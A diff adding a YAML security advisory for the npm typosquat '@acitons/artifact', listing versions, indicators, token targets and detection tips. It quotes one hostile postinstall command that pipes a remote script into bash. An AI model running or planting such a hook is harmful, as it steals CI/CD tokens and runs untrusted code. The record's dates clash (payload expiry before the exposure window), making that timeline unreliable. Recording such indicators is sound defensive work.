@@ -1,0 +1,64 @@
+id: acitons-artifact-typosquat-2025-11
+name: "@acitons/artifact — GitHub Actions typosquat"
+severity: high
+ecosystem: npm
+
+description: >
+  Malicious package "@acitons/artifact" typosquatted the legitimate
+  "@actions/artifact" (206k+ downloads). Swapped letters "ti" → "it"
+  in the scope. Targeted GitHub-owned CI/CD pipelines to steal build
+  tokens, then use them to publish further malicious artifacts. Binary
+  payload had a time-based expiry to evade detection — would not execute
+  after 2025-11-06 UTC. Undetected by antivirus at time of discovery.
+
+affected_packages:
+  - name: "@acitons/artifact"
+    legitimate: "@actions/artifact"
+    swap: "ti → it in scope name"
+    malicious_versions: ["4.0.13", "4.0.12", "4.0.11", "4.0.10", "4.0.9", "4.0.8"]
+
+indicators:
+  - type: typosquat_name
+    method: letter_swap_in_scope
+    legitimate: "@actions/artifact"
+    typosquat: "@acitons/artifact"
+    swap_detail: "actions → acitons (ti swapped to it)"
+
+  - type: postinstall_hook
+    downloads: binary
+    command: "curl https://gist.github.com/[redacted] | bash"
+
+  - type: timed_expiry
+    expires: "2025-11-06T00:00:00Z"
+    purpose: evade detection after campaign ends
+
+  - type: token_exfiltration
+    targets:
+      - GITHUB_TOKEN (CI/CD environment)
+      - NPM_TOKEN
+      - build secrets in environment variables
+
+iocs:
+  payload_type: compiled_shell_script_via_shc
+  binary_names: ["harness", "tester"]
+  target: github_ci_cd_tokens
+
+exposure_window:
+  start: "2025-11-07T00:00:00Z"
+  end: "2025-11-10T00:00:00Z"
+
+impact:
+  legitimate_package_downloads: 206000
+  payload_type: token_stealer
+  target: ci_cd_pipelines
+
+detection_tips: >
+  Always verify the exact scope of GitHub Actions npm packages.
+  "@actions/" is legitimate. "@acitons/", "@actons/", "@actins/" etc
+  are typosquats. Check for single-character transpositions in scopes.
+
+references:
+  - https://www.veracode.com/blog/malicious-npm-package-targeting-github-actions/
+
+published: 2025-11-07
+author: phalanx-community
